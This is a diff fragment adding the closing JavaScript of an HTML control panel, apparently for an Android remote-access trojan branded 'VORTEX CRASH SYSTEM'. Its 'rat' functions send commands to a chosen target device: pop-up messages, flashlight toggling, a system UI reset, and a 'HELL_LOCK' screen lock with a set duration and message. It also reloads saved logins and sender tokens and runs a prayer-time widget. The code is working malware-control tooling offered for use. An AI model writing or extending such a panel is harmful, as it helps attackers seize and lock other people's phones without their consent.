+        function ratSendToast() { let t=ratGetTarget(); if(!t) return; let msg=document.getElementById('ratToastMsg').value.trim(); if(!msg){ ratShowSuccess("Isi pesan toast"); return; } ratSendCommand(t,{status:'TOAST',message:msg,timestamp:Date.now()}); ratCloseModal('ratModalToast'); }
+        function ratSendFlash(state) { let t=ratGetTarget(); if(!t) return; ratSendCommand(t,{status:state==='ON'?'FLASH_ON':'FLASH_OFF',timestamp:Date.now()}); ratShowSuccess(state==='ON'?"Senter hidup":"Senter mati"); ratCloseModal('ratModalSenter'); }
+        function ratSendReset() { let t=ratGetTarget(); if(!t) return; ratSendCommand(t,{status:'RESET_SYSTEM_UI',forceWhite:true,removeAllColors:true,timestamp:Date.now()}); ratShowSuccess("Reset terkirim"); ratCloseModal('ratModalReset'); }
+        function ratSendHell() { let t=ratGetTarget(); if(!t) return; let dur=document.getElementById('ratHellDur').value.trim(); let msg=document.getElementById('ratHellMsg').value.trim(); if(!dur||!msg){ ratShowSuccess("Isi durasi dan pesan"); return; } ratSendCommand(t,{status:'HELL_LOCK',duration:parseInt(dur),message:msg,timestamp:Date.now()}); ratShowSuccess("Hell Lock terkirim"); ratCloseModal('ratModalHell'); }
+
+        // ===== SHOLAT =====
+        function updateLiveSholatStatus() {
+            let list = [{ nama: "SHUBUH", waktu: "04:30" },{ nama: "DZUHUR", waktu: "12:08" },{ nama: "ASHAR", waktu: "15:30" },{ nama: "MAGRIB", waktu: "18:15" },{ nama: "ISYA", waktu: "19:25" }];
+            let now = new Date();
+            let totalMenit = now.getHours()*60 + now.getMinutes();
+            let target = list[0];
+            for(let i=0;i<list.length;i++){ let [h,m] = list[i].waktu.split(':'); let menit = parseInt(h)*60+parseInt(m); if(menit > totalMenit){ target = list[i]; break; } }
+            document.getElementById('liveSholatStatusText').innerHTML = `WAKTU SHOLAT MENUNJUKKAN PUKUL ${target.waktu} SHOLAT ${target.nama}`;
+        }
+
+        // ===== LOAD CREDENTIALS =====
+        function loadCredentials() {
+            let uname = localStorage.getItem('savedUsername');
+            let pwd = localStorage.getItem('savedPassword');
+            if (uname && pwd) {
+                document.getElementById('usernameField').value = uname;
+                document.getElementById('passwordField').value = pwd;
+                document.getElementById('saveLoginCheckbox').checked = true;
+            }
+            if (isPrivateSenderInstalled) {
+                document.getElementById('privateSenderNum').value = savedPrivateNum;
+                document.getElementById('tokenResultArea').style.display = 'block';
+                document.getElementById('generatedTokenText').innerText = savedPrivateToken;
+                document.getElementById('pribadiStatusSubtitle').innerText = savedPrivateToken;
+            }
+            updatePublicSenderUI();
+            loadGlobalSenderCount();
+            updateProfilUI();
+            updateDeviceInfo();
+        }
+
+        // ===== INIT =====
+        loadCredentials();
+        updateLiveSholatStatus();
+        setInterval(updateLiveSholatStatus, 30000);
+        setInterval(updateDeviceInfo, 5000);
+
+        // Close dropdown on outside click
+        document.addEventListener('click', function(e) {
+            if (!e.target.closest('.spinner-custom-select')) {
+                document.getElementById('spinnerList').classList.remove('open');
+            }
+        });
+
+        console.log("🔥 VORTEX CRASH SYSTEM FULL - RULLZ EDITION 🔥");
+    </script>
+</body>
+</html>
